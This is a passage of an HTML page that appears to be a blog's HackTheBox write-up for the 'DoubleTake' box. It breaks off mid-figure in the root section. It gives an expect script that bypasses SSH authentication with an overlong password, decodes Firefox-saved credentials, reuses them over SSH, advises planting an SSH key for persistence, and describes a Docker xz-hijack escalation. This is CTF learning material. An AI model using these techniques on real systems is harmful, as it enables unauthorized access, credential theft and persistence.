@@ -1,0 +1,690 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; base-uri 'self'; form-action 'self'; object-src 'none'; script-src 'self' https://static.cloudflareinsights.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com; font-src 'self' https://fonts.gstatic.com; img-src 'self' data:; connect-src 'self' https://cloudflareinsights.com; worker-src 'self' blob:;">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+<style>.writeup-back-link:hover{transform:translateX(-2px);background:rgba(26,26,24,1)!important;}</style>
+<title>HTB: DoubleTake — S. Markakis</title>
+<meta name="description" content="An Easy Linux box that chains two fresh 2026 CVEs: SSHole (CVE-2026-123158) logs you in as a locked account because musl's crypt() and the shadow placeholder are both '*', and CVE-2026-41567 makes the host-root Docker daemon run a planted xz decompressor from an uploaded tar — chroot /proc/1/root for root.">
+<meta property="og:title" content="HTB: DoubleTake — S. Markakis">
+<meta property="og:description" content="An Easy Linux box that chains two fresh 2026 CVEs: SSHole (CVE-2026-123158) logs you in as a locked account because musl's crypt() and the shadow placeholder are both '*', and CVE-2026-41567 makes the host-root Docker daemon run a planted xz decompressor from an uploaded tar — chroot /proc/1/root for root.">
+<meta property="og:type" content="article">
+<meta property="og:url" content="https://s-markakis.github.io/writeups/htb-doubletake.html">
+<meta property="og:image" content="https://s-markakis.github.io/writeups/assets/og/htb-doubletake.png">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://s-markakis.github.io/writeups/assets/og/htb-doubletake.png">
+<link rel="canonical" href="https://s-markakis.github.io/writeups/htb-doubletake.html">
+
+
+
+
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Barlow+Condensed:wght@700;800&family=Barlow:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../style.css">
+<style>
+  :root {
+    --bg:        #eae8e3;
+    --bg-code:   #dddbd5;
+    --bg-term:   #d4d2cc;
+    --text:      #888880;
+    --text-dark: #1a1a18;
+    --text-mid:  #555550;
+    --border:    #c8c6c0;
+    --tag-bg:    #d8d6d0;
+    --tag-text:  #555550;
+    --accent:    #1a1a18;
+    --t-user:    #4a7c59;
+    --t-host:    #5a6e8a;
+    --t-path:    #7a6040;
+    --t-cmd:     #1a1a18;
+    --t-out:     #666660;
+    --t-yellow:  #8a7030;
+    --t-red:     #8a3030;
+    --t-green:   #3a6a48;
+    --t-comment: #aaa89f;
+    --t-blue:    #3a5a7a;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  html { scroll-behavior: smooth; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Barlow', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    -webkit-font-smoothing: antialiased;
+  }
+
+  .wrapper {
+    position: relative;
+    z-index: 1;
+    width: 100%;
+    max-width: 780px;
+    margin: 0 auto;
+    padding: 4rem 2rem 8rem;
+  }
+
+  .post-header { margin-bottom: 2.5rem; }
+
+  h1 {
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 800;
+    font-size: 3.2rem;
+    line-height: 1.05;
+    color: var(--text-dark);
+    letter-spacing: -.01em;
+    margin-bottom: 1rem;
+  }
+
+  .post-meta {
+    display: flex;
+    align-items: center;
+    gap: 1rem;
+    font-size: 0.85rem;
+    color: var(--text);
+    flex-wrap: wrap;
+  }
+  .post-meta .date { color: var(--text); }
+
+  .tag {
+    background: var(--tag-bg);
+    color: var(--tag-text);
+    font-size: 0.72rem;
+    font-weight: 600;
+    letter-spacing: .08em;
+    text-transform: uppercase;
+    padding: .2rem .6rem;
+    border-radius: 3px;
+  }
+  .tag-htb  { background: #c8d8c0; color: #2a4a28; }
+  .tag-lin  { background: #d8d0c0; color: #4a3a20; }
+  .tag-win  { background: #c0d0e0; color: #1e3a5a; }
+
+  .divider {
+    border: none;
+    border-top: 1px solid var(--border);
+    margin: 2rem 0;
+  }
+
+  .overview {
+    background: var(--bg-code);
+    border-left: 3px solid var(--text-dark);
+    padding: 1.2rem 1.5rem;
+    margin: 2rem 0;
+    font-size: 0.95rem;
+    line-height: 1.7;
+    color: var(--text-mid);
+  }
+
+  .chain {
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: .4rem;
+    background: var(--bg-code);
+    border: 1px solid var(--border);
+    padding: .9rem 1.2rem;
+    border-radius: 4px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.74rem;
+    margin: 1.5rem 0 2.5rem;
+    color: var(--text-mid);
+  }
+  .chain-node {
+    background: var(--bg);
+    border: 1px solid var(--border);
+    color: var(--text-dark);
+    padding: .2rem .7rem;
+    border-radius: 3px;
+    font-weight: 500;
+  }
+  .chain-arrow { color: var(--text); }
+
+  h2 {
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 800;
+    font-size: 1.9rem;
+    color: var(--text-dark);
+    margin: 3rem 0 .8rem;
+    letter-spacing: -.01em;
+  }
+
+  h3 {
+    font-family: 'Barlow', sans-serif;
+    font-weight: 600;
+    font-size: 1.1rem;
+    color: var(--text-dark);
+    margin: 2rem 0 .6rem;
+  }
+
+  p { color: var(--text); margin-bottom: 1rem; }
+
+  strong { color: var(--text-dark); font-weight: 600; }
+
+  a { color: var(--text-mid); }
+
+  code {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.82em;
+    background: var(--bg-code);
+    border: 1px solid var(--border);
+    color: var(--text-mid);
+    padding: .1em .4em;
+    border-radius: 3px;
+  }
+
+  .terminal {
+    background: var(--bg-term);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 1.4rem 0;
+    overflow: hidden;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.8rem;
+    line-height: 1.65;
+  }
+  .term-bar {
+    background: var(--bg-code);
+    border-bottom: 1px solid var(--border);
+    padding: .45rem 1rem;
+    display: flex;
+    align-items: center;
+    gap: .4rem;
+  }
+  .dot { width: 11px; height: 11px; border-radius: 50%; }
+  .dr { background: #c07070; }
+  .dy { background: #b8a050; }
+  .dg { background: #60a070; }
+  .term-label {
+    margin-left: auto;
+    font-size: 0.7rem;
+    color: var(--text);
+    letter-spacing: .05em;
+  }
+  .term-body {
+    padding: 1rem 1.3rem;
+    overflow-x: auto;
+    white-space: pre;
+  }
+
+  .pu  { color: var(--t-user);    font-weight: 700; }
+  .ph  { color: var(--t-host);    font-weight: 700; }
+  .pp  { color: var(--t-path); }
+  .ps  { color: var(--t-comment); }
+  .pd  { color: var(--text-mid); }
+  .pc  { color: var(--t-cmd);     font-weight: 500; }
+  .po  { color: var(--t-out); }
+  .py  { color: var(--t-yellow); }
+  .pr  { color: var(--t-red); }
+  .pg  { color: var(--t-green); }
+  .pb  { color: var(--t-blue); }
+  .pco { color: var(--t-comment); }
+
+  .alert {
+    padding: .9rem 1.2rem;
+    margin: 1.4rem 0;
+    border-left: 3px solid;
+    font-size: 0.92rem;
+    border-radius: 0 4px 4px 0;
+  }
+  .alert-info    { background: #d8dde8; border-color: var(--t-blue);  color: #2a3a5a; }
+  .alert-warn    { background: #e8e0c8; border-color: var(--t-yellow); color: #5a4010; }
+  .alert-success { background: #d0ddd0; border-color: var(--t-green); color: #1a3a20; }
+
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 1.4rem 0;
+    font-size: 0.88rem;
+  }
+  th {
+    text-align: left;
+    padding: .55rem 1rem;
+    font-family: 'Barlow Condensed', sans-serif;
+    font-weight: 700;
+    font-size: 0.8rem;
+    letter-spacing: .08em;
+    text-transform: uppercase;
+    color: var(--text-mid);
+    border-bottom: 2px solid var(--border);
+    background: var(--bg-code);
+  }
+  td {
+    padding: .5rem 1rem;
+    border-bottom: 1px solid var(--border);
+    color: var(--text);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 0.78rem;
+  }
+  tr:hover td { background: var(--bg-code); }
+
+  ul, ol { padding-left: 1.5rem; margin-bottom: 1rem; }
+  li { color: var(--text); margin-bottom: .3rem; }
+
+  .st td:nth-child(1) { color: var(--text-dark); font-weight: 600; }
+  .st td:nth-child(2) { color: var(--text-mid); }
+
+  footer {
+    border-top: 1px solid var(--border);
+    padding: 2rem 3rem;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    font-size: 0.82rem;
+    color: var(--text);
+  }
+  footer a { color: var(--text-mid); text-decoration: none; }
+  footer a:hover { color: var(--text-dark); }
+
+  .back {
+    display: inline-flex;
+    align-items: center;
+    gap: .4rem;
+    font-size: 0.85rem;
+    color: var(--text);
+    text-decoration: none;
+    margin-bottom: 2.5rem;
+    transition: color .15s;
+  }
+  .back:hover { color: var(--text-dark); }
+
+  .screenshot {
+    max-width: 100%;
+    height: auto;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    margin: 1.6rem auto;
+    display: block;
+  }
+  picture { display: block; }
+
+  @media (max-width: 600px) {
+    nav { padding: 1rem 1.2rem; }
+    .wrapper { padding: 2rem 1.2rem 5rem; }
+    h1 { font-size: 2.4rem; }
+  }
+</style>
+<script src="../js/theme.js"></script>
+<style>
+  body.dark {
+    --bg:#0f0f0f; --bg-code:#161616; --bg-term:#161616; --border:#2a2a2a;
+    --text:#959086; --text-dark:#f4f3ef; --text-mid:#d4d2cc;
+    --tag-bg:#1e1e1e; --tag-text:#999690; --accent:#f4f3ef;
+    --t-user:#6a9c79; --t-host:#7a8eaa; --t-path:#9a8060; --t-cmd:#f4f3ef;
+    --t-out:#a6a69c; --t-yellow:#aa9050; --t-red:#aa5050; --t-green:#5a8a68;
+    --t-comment:#7a7870; --t-blue:#5a7a9a;
+  }
+</style>
+<style>
+  .htb-cta{display:flex;gap:.6rem;flex-wrap:wrap;margin:1.5rem 0}
+  .htb-cta.top{margin-top:.4rem}
+  .htb-cta a{flex:1 1 220px;display:flex;align-items:center;gap:.75rem;padding:.75rem .9rem;background:var(--bg-code);border:1px solid var(--border);border-radius:8px;text-decoration:none;color:var(--text-dark);font-family:'Barlow',sans-serif;transition:transform .15s,border-color .15s,background .15s}
+  .htb-cta a:hover{transform:translateY(-2px);border-color:var(--text-dark);background:var(--bg-term)}
+  .htb-cta svg{width:20px;height:20px;flex:none;stroke:var(--text-dark);fill:none;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+  .htb-cta .l-t{display:block;font-family:'Barlow Condensed',sans-serif;font-weight:600;font-size:1.02rem;letter-spacing:.01em;line-height:1.15;color:var(--text-dark)}
+  .htb-cta .l-s{display:block;font-size:.72rem;color:var(--text-mid);line-height:1.25}
+  .htb-cta .l-x{margin-left:auto;color:var(--text-mid);font-size:.95rem}
+</style>
+<script id="sp1r4-jsonld" type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "HTB: DoubleTake",
+  "description": "HackTheBox DoubleTake — an Easy Linux box that chains two fresh 2026 CVEs. Foothold is SSHole (CVE-2026-123158): on musl/Alpine without PAM, musl's crypt() returns its error sentinel '*' for any password over 256 bytes, and OpenSSH compares that against a locked account whose shadow hash is literally '*' — so an overlong password logs you in as a disabled user. Firefox-saved credentials pivot to a real user over SSH. Root is CVE-2026-41567: the Zentara deploy API hands tar uploads to the Docker daemon, which runs the xz decompressor from inside the uploaded filesystem — so a plain tar plants a malicious /usr/bin/xz and a follow-up .tar.xz makes the host-root daemon execute it, chroot into /proc/1/root and own the host.",
+  "datePublished": "2026-12-02",
+  "dateModified": "2026-12-02",
+  "author": {
+    "@type": "Person",
+    "name": "S. Markakis",
+    "url": "https://s-markakis.github.io/"
+  },
+  "publisher": {
+    "@type": "Person",
+    "name": "S. Markakis",
+    "url": "https://s-markakis.github.io/"
+  },
+  "url": "https://s-markakis.github.io/writeups/htb-doubletake.html",
+  "image": "https://s-markakis.github.io/writeups/assets/og/htb-doubletake.png",
+  "keywords": [
+    "offensive",
+    "htb"
+  ],
+  "mainEntityOfPage": {
+    "@type": "WebPage",
+    "@id": "https://s-markakis.github.io/blog.html#htb-doubletake"
+  },
+  "timeRequired": "PT10M"
+}
+</script>
+</head>
+<body class="has-nav">
+<nav id="site-nav"></nav>
+<a href="../blog.html" class="writeup-back-link" style="position:fixed;top:66px;left:18px;z-index:51;display:inline-flex;align-items:center;gap:8px;padding:8px 14px;background:rgba(26,26,24,0.92);color:#eae8e3;font-family:'Barlow',sans-serif;font-size:12px;font-weight:500;letter-spacing:0.04em;text-decoration:none;border-radius:4px;border:0.5px solid rgba(234,232,227,0.15);backdrop-filter:blur(8px);transition:transform 0.18s,background 0.18s;"><svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="19" y1="12" x2="5" y2="12"/><polyline points="12 19 5 12 12 5"/></svg>Back to blog</a>
+
+<div class="wrapper">
+
+  <a class="back" href="https://s-markakis.github.io/blog.html">← Back to posts</a>
+
+  <div class="post-header">
+    <h1>HTB: DoubleTake</h1>
+    <div class="post-meta">
+      <span class="date">December 2, 2026</span>
+      <span class="tag tag-htb">HackTheBox</span>
+      <span class="tag tag-lin">Linux</span>
+      <span class="tag">OpenSSH / SSHole</span>
+      <span class="tag">Docker escape</span>
+      <span>&nbsp;10 min read</span>
+    </div>
+  </div>
+
+  <div class="htb-cta top">
+  <a href="https://app.hackthebox.com/users/332355" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><polygon points="12 2 22 8.5 22 15.5 12 22 2 15.5 2 8.5"/><line x1="12" y1="22" x2="12" y2="15.5"/><polyline points="22 8.5 12 15.5 2 8.5"/></svg>
+    <span><span class="l-t">HackTheBox</span><span class="l-s">My HTB profile &amp; more boxes</span></span>
+    <span class="l-x">↗</span>
+  </a>
+  <a href="https://github.com/s-markakis" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><path d="M9 19c-5 1.5-5-2.5-7-3m14 6v-3.87a3.37 3.37 0 0 0-.94-2.61c3.14-.35 6.44-1.54 6.44-7A5.44 5.44 0 0 0 20 4.77 5.07 5.07 0 0 0 19.91 1S18.73.65 16 2.48a13.38 13.38 0 0 0-7 0C6.27.65 5.09 1 5.09 1A5.07 5.07 0 0 0 5 4.77a5.44 5.44 0 0 0-1.5 3.78c0 5.42 3.3 6.61 6.44 7A3.37 3.37 0 0 0 9 18.13V22"/></svg>
+    <span><span class="l-t">GitHub</span><span class="l-s">Open-source security &amp; automation tools</span></span>
+    <span class="l-x">↗</span>
+  </a>
+</div>
+
+  <hr class="divider">
+
+  <div class="overview">
+    DoubleTake earns its name: two fresh 2026 CVEs, each a "wait, that's really all it takes?" bug. The foothold is <strong>SSHole</strong> (<strong>CVE-2026-123158</strong>) — on a musl/Alpine host without PAM, an <em>overlong</em> password logs you in as a <em>locked</em> account, because musl's <code>crypt()</code> and the account's shadow field happen to both be the single character <code>*</code>. Inside the container, a Firefox password store hands over a real user's credentials, which work as-is over SSH for the user flag. Root is <strong>CVE-2026-41567</strong>: the "Zentara" deploy API feeds tar uploads to the Docker daemon, and Docker runs the <code>xz</code> decompressor from <em>inside the uploaded filesystem</em> — so one plain tar plants a malicious <code>/usr/bin/xz</code>, a second <code>.tar.xz</code> makes the host-root daemon run it, and a <code>chroot</code> into <code>/proc/1/root</code> owns the host. Everything ran from an Apple-silicon Mac: <code>ssh</code>, <code>curl</code>, <code>expect</code>, and a one-file C helper.
+  </div>
+
+  <figure style="margin:1.6rem 0 2rem;">
+    <svg viewBox="0 0 760 400" width="100%" role="img" aria-label="DoubleTake attack chain ladder: nginx HTTP Basic realm Zentara plus OpenSSH 10.6 on 22, to SSHole CVE-2026-123158 logging in as the locked alpine account via an overlong password, to a shell inside an Alpine container, to Firefox logins.json leaking bob's credentials, to SSH as bob and the user flag, to the Zentara deploy API feeding tar uploads to Docker, to CVE-2026-41567 running a planted xz as host root, to a chroot into proc 1 root giving root." style="font-family:'JetBrains Mono',monospace;font-size:12px;">
+      <defs><marker id="cd" markerWidth="9" markerHeight="9" refX="4" refY="7" orient="auto"><path d="M1,0 L7,0 L4,7 Z" fill="var(--text-mid)"/></marker></defs>
+      <rect x="40" y="12" width="330" height="40" rx="7" fill="var(--bg-code)" stroke="var(--text-dark)" stroke-width="1.5"/>
+      <text x="56" y="37" fill="var(--text-dark)" font-weight="700">22 OpenSSH 10.6 · 80 nginx "Zentara"</text>
+      <text x="720" y="37" text-anchor="end" fill="var(--text-mid)">recon</text>
+      <line x1="205" y1="52" x2="205" y2="68" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="70" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--t-red)" stroke-width="1.5"/>
+      <text x="56" y="95" fill="var(--text-dark)" font-weight="700">SSHole — overlong password</text>
+      <text x="720" y="95" text-anchor="end" fill="var(--t-red)" font-weight="700">CVE-2026-123158</text>
+      <line x1="205" y1="110" x2="205" y2="126" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="128" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--t-blue)" stroke-width="1.5"/>
+      <text x="56" y="153" fill="var(--text-dark)" font-weight="700">shell in Alpine container</text>
+      <text x="720" y="153" text-anchor="end" fill="var(--t-blue)" font-weight="700">alpine</text>
+      <line x1="205" y1="168" x2="205" y2="184" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="186" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--t-yellow)" stroke-width="1.5"/>
+      <text x="56" y="211" fill="var(--text-dark)" font-weight="700">Firefox logins.json → creds</text>
+      <text x="720" y="211" text-anchor="end" fill="var(--t-yellow)">reused password</text>
+      <line x1="205" y1="226" x2="205" y2="242" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="244" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--t-blue)" stroke-width="2"/>
+      <text x="56" y="269" fill="var(--text-dark)" font-weight="700">SSH as the real user</text>
+      <text x="720" y="269" text-anchor="end" fill="var(--t-blue)" font-weight="700">USER FLAG · bob</text>
+      <line x1="205" y1="284" x2="205" y2="300" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="302" width="330" height="40" rx="7" fill="var(--bg-term)" stroke="var(--t-red)" stroke-width="1.5"/>
+      <text x="56" y="327" fill="var(--text-dark)" font-weight="700">Zentara /deploy → Docker xz</text>
+      <text x="720" y="327" text-anchor="end" fill="var(--t-red)" font-weight="700">CVE-2026-41567</text>
+      <line x1="205" y1="342" x2="205" y2="358" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd)"/>
+      <rect x="40" y="360" width="330" height="36" rx="7" fill="var(--bg-code)" stroke="var(--t-green)" stroke-width="2.5"/>
+      <text x="56" y="383" fill="var(--text-dark)" font-weight="700">chroot /proc/1/root → root.txt</text>
+      <text x="720" y="383" text-anchor="end" fill="var(--t-green)" font-weight="700">root · ROOT</text>
+    </svg>
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;">Two CVEs, one reused password between them — the whole box in one ladder.</figcaption>
+  </figure>
+
+  <h2>Reconnaissance</h2>
+
+  <p>A full TCP scan is as minimal as it gets: SSH and HTTP. The OpenSSH banner is the first tell — <strong>10.6</strong>, the exact line SSHole lives on — and the web root throws an HTTP Basic prompt for realm <strong>Zentara</strong> before serving anything.</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">nmap</span>
+    </div>
+    <div class="term-body"><span class="pd">$ </span><span class="pc">nmap -Pn -n -sCV -p- --min-rate 1500 &lt;target&gt;</span>
+<span class="po">22/tcp open  ssh     </span><span class="py">OpenSSH 10.6</span><span class="po"> (protocol 2.0)
+80/tcp open  http    nginx 1.24.0 (Ubuntu)
+|_http-auth:  Basic realm=</span><span class="pg">Zentara</span><span class="po">
+|_http-title: 401 Unauthorized</span></div>
+  </div>
+
+  <p>Two independent leads, no credentials for either. The SSH version is the one worth chasing first — OpenSSH 10.6 on an otherwise-current box is a deliberate signpost.</p>
+
+  <h2>Foothold — SSHole (CVE-2026-123158)</h2>
+
+  <p>SSHole is an authentication bypass that only fires under a specific stack: <strong>musl libc</strong> (Alpine), <strong>no PAM</strong>, <code>PasswordAuthentication yes</code>, and at least one account <em>locked</em> with a shadow field of <code>*</code>. All four hold here — the SSH service is running inside an Alpine container. The bug is almost too simple to believe:</p>
+
+  <ul>
+    <li>musl's <code>crypt()</code> rejects any key longer than <strong>256 bytes</strong> and returns its <em>error sentinel</em> — the single character <code>*</code> — instead of a hash.</li>
+    <li>A disabled account (here, <code>alpine</code>) stores <code>*</code> in its shadow field precisely <em>because</em> no password should ever match it.</li>
+    <li>OpenSSH hashes your attempt and compares it to the stored field with <code>strcmp()</code>. Feed it a 257+ byte password and the comparison becomes <code>strcmp("*", "*")</code> → <strong>0</strong> → authenticated.</li>
+  </ul>
+
+  <figure style="margin:1.8rem 0;">
+    <svg viewBox="0 0 760 250" width="100%" role="img" aria-label="SSHole mechanism: a normal short password is hashed by musl crypt into a dollar-6 hash and compared against the stored hash, not equal, denied. An overlong password over 256 bytes makes musl crypt return the error sentinel asterisk, which is compared against the locked account's stored asterisk, equal, so access is granted." style="font-family:'JetBrains Mono',monospace;font-size:11.5px;">
+      <text x="20" y="28" fill="var(--text-mid)" font-weight="700">normal account (has a real hash)</text>
+      <rect x="20" y="40" width="150" height="34" rx="6" fill="var(--bg-code)" stroke="var(--text-dark)" stroke-width="1.3"/>
+      <text x="95" y="61" text-anchor="middle" fill="var(--text-dark)">short password</text>
+      <line x1="170" y1="57" x2="214" y2="57" stroke="var(--text-mid)" stroke-width="1.6" marker-end="url(#cd2)"/>
+      <rect x="216" y="40" width="150" height="34" rx="6" fill="var(--bg-term)" stroke="var(--text-dark)" stroke-width="1.3"/>
+      <text x="291" y="61" text-anchor="middle" fill="var(--text-dark)">crypt() → $6$…hash</text>
+      <line x1="366" y1="57" x2="410" y2="57" stroke="var(--text-mid)" stroke-width="1.6" marker-end="url(#cd2)"/>
+      <rect x="412" y="40" width="190" height="34" rx="6" fill="var(--bg-term)" stroke="var(--text-mid)" stroke-width="1.3"/>
+      <text x="507" y="61" text-anchor="middle" fill="var(--text-mid)">strcmp(hash, stored) ≠ 0</text>
+      <text x="740" y="61" text-anchor="end" fill="var(--t-green)" font-weight="700">denied ✓</text>
+
+      <defs><marker id="cd2" markerWidth="9" markerHeight="9" refX="7" refY="4" orient="auto"><path d="M0,1 L7,4 L0,7 Z" fill="var(--text-mid)"/></marker></defs>
+
+      <line x1="20" y1="100" x2="740" y2="100" stroke="var(--border)" stroke-width="1"/>
+
+      <text x="20" y="134" fill="var(--t-red)" font-weight="700">locked account "alpine" (shadow field = *)</text>
+      <rect x="20" y="146" width="150" height="40" rx="6" fill="var(--bg-code)" stroke="var(--t-red)" stroke-width="1.6"/>
+      <text x="95" y="164" text-anchor="middle" fill="var(--text-dark)">password</text>
+      <text x="95" y="180" text-anchor="middle" fill="var(--t-red)" font-weight="700">&gt; 256 bytes</text>
+      <line x1="170" y1="166" x2="214" y2="166" stroke="var(--t-red)" stroke-width="1.8" marker-end="url(#cd2)"/>
+      <rect x="216" y="146" width="150" height="40" rx="6" fill="var(--bg-term)" stroke="var(--t-red)" stroke-width="1.6"/>
+      <text x="291" y="164" text-anchor="middle" fill="var(--text-dark)">crypt() rejects key</text>
+      <text x="291" y="180" text-anchor="middle" fill="var(--t-red)" font-weight="700">returns "*"</text>
+      <line x1="366" y1="166" x2="410" y2="166" stroke="var(--t-red)" stroke-width="1.8" marker-end="url(#cd2)"/>
+      <rect x="412" y="146" width="190" height="40" rx="6" fill="var(--bg-term)" stroke="var(--t-red)" stroke-width="1.6"/>
+      <text x="507" y="164" text-anchor="middle" fill="var(--text-dark)">strcmp("*", "*")</text>
+      <text x="507" y="180" text-anchor="middle" fill="var(--t-red)" font-weight="700">= 0</text>
+      <text x="740" y="170" text-anchor="end" fill="var(--t-red)" font-weight="700">GRANTED ✗</text>
+    </svg>
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;">OpenSSH treats crypt()'s error value as if it were a hash. musl's error value is <code>*</code>; a locked account's placeholder is <code>*</code>. They collide.</figcaption>
+  </figure>
+
+  <p>One wrinkle in practice: the first attempt on a connection doesn't take. OpenSSH needs a <em>donor salt</em> from a real account before it will run the attempt against a <code>*</code> field, and that only gets primed after a first (failed) password. The reliable recipe is <strong>two attempts on one connection</strong> — a short wrong password to prime, then the overlong one — which rules out a single-shot <code>sshpass</code> and calls for <code>expect</code>:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">sshole.exp — two prompts, one connection</span>
+    </div>
+    <div class="term-body"><span class="pco"># attempt 1: any short wrong password (primes the donor-salt cache)</span>
+<span class="pco"># attempt 2: a 257–1024 byte password, e.g. 300 × "A"</span>
+<span class="pc">spawn ssh -o PreferredAuthentications=password alpine@&lt;target&gt;</span>
+<span class="pc">expect -re "password:"  { send "wrongpass1\r"; exp_continue }</span>
+<span class="pc">expect -re "password:"  { send "[string repeat A 300]\r" }</span>
+<span class="pco"># TERM=dumb so the client's cursor-query escapes don't corrupt the prompt regex</span>
+<span class="pd">alpine:~$ </span><span class="pc">id</span>
+<span class="pg">uid=1000(alpine) gid=1000(alpine) groups=1000(alpine)</span>
+<span class="pd">alpine:~$ </span><span class="pc">cat /.dockerenv &amp;&amp; hostname</span>  <span class="po">7f906e0ee8ec  ← inside an Alpine container</span></div>
+  </div>
+
+  <div class="alert alert-warn">Hammering failed SSH attempts quickly trips OpenSSH 10.6's per-source penalty system — connections start returning <code>"Not allowed at this time"</code>. If that banner appears, cool down ~3 minutes before retrying. Because the bypass itself is fragile, the first thing to do once inside is make access durable: drop your own public key into <code>~/.ssh/authorized_keys</code> so you never have to re-run the two-attempt dance.</div>
+
+  <h2>User — a password hiding in Firefox</h2>
+
+  <p>The <code>alpine</code> user is unprivileged and the container is sparse, but a Firefox profile is sitting in the home directory, and Firefox stores saved logins in <code>logins.json</code>. When no master password is set, <code>encType 0</code> means the "encrypted" fields are nothing more than <strong>base64</strong>:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">~/.mozilla/firefox/*/logins.json</span>
+    </div>
+    <div class="term-body"><span class="pd">alpine:~$ </span><span class="pc">cat .mozilla/firefox/zentara.default/logins.json | python3 -m json.tool</span>
+<span class="po">"hostname":          "http://172.17.0.1",
+"httpRealm":         "</span><span class="pg">Zentara</span><span class="po">",
+"encType":           0,
+"encryptedUsername": "</span><span class="py">Ym9i</span><span class="po">",
+"encryptedPassword": "</span><span class="py">Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ==</span><span class="po">"</span>
+<span class="pd">alpine:~$ </span><span class="pc">echo Ym9i | base64 -d; echo Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ== | base64 -d</span>
+<span class="pg">bob
+CorrectHorseBatteryStaple</span></div>
+  </div>
+
+  <p>The <code>172.17.0.1</code> host is the Docker bridge gateway — the real box, outside the container — and its realm is the same <strong>Zentara</strong> that greeted the scan. Those credentials turn out to be reused three ways: the Zentara web app's HTTP Basic auth, <em>and</em> a genuine SSH account on the host. SSH in as <code>bob</code> for the user flag:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">pivot to the host as bob</span>
+    </div>
+    <div class="term-body"><span class="pd">$ </span><span class="pc">ssh bob@&lt;target&gt;</span>   <span class="po"># CorrectHorseBatteryStaple</span>
+<span class="pd">bob@doubletake:~$ </span><span class="pc">id</span>
+<span class="pg">uid=1000(bob) gid=1000(bob) groups=1000(bob)</span>
+<span class="pd">bob@doubletake:~$ </span><span class="pc">cat user.txt</span>  <span class="pg">[redacted — user flag]</span></div>
+  </div>
+
+  <h2>Root — Docker's compressed-upload RCE (CVE-2026-41567)</h2>
+
+  <p>Zentara is a thin deployment front-end for Docker. Authenticated as <code>bob</code>, <code>GET /status</code> reports the engine version and <code>POST /deploy</code> accepts a tar <code>archive</code> plus a <code>workspace</code> path and unpacks it into a container through the Docker API. That upload path is exactly where <strong>CVE-2026-41567</strong> lives.</p>
+
+  <p>The real root cause, in Docker's own terms: when the daemon receives a <em>compressed</em> archive via <code>PUT /containers/{id}/archive</code> (what <code>docker cp -</code> uses), it decompresses it by shelling out to a helper — <code>xz</code> or <code>gzip</code> — <strong>resolved from inside the container's own filesystem, not the host's trusted PATH</strong>. The daemon runs as root on the host, so whatever <code>xz</code> the container filesystem supplies executes <em>as host root</em>. A plain, uncompressed tar is not affected — which is the whole reason the exploit takes <em>two</em> uploads:</p>
+
+  <figure style="margin:1.8rem 0;">
+    <svg viewBox="0 0 760 240" width="100%" role="img" aria-label="Two-upload Docker xz hijack: upload one is a plain uncompressed tar containing usr/bin/xz, a malicious static binary, which is unpacked into the container filesystem but not executed. Upload two is a tar.xz compressed archive, and to decompress it the host-root Docker daemon runs the xz helper it finds in the container filesystem, which is the planted malicious one, executing attacker code as host root." style="font-family:'JetBrains Mono',monospace;font-size:11.5px;">
+      <rect x="20" y="24" width="340" height="86" rx="8" fill="var(--bg-code)" stroke="var(--text-dark)" stroke-width="1.4"/>
